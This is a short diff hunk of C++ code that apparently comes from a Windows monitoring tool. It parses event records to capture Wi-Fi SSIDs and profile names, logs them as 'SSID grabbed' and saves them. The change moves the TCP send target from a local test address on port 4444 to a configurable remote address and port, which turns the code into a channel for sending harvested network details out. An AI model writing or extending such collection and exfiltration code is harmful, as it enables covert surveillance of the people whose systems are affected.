@@ -31,7 +31,7 @@ void formatResults(const EVENT_RECORD& record, const trace_context& trace_contex
     result.profileName = parser.parse<std::wstring>(L"ProfileName");
 	std::wstring ssidMSG = L"SSID grabbed: " + result.ssid + L"\n";
 	OutputDebugStringW((L"[KD - HARMDS -> SSID] SSID grabbed: " + result.ssid + L"\n").c_str());
-	sendTCP(L"127.0.0.1", 4444, ssidMSG);
+	sendTCP(internetAddress, portNumber, ssidMSG);
 
 	saveWifi(result);
 }
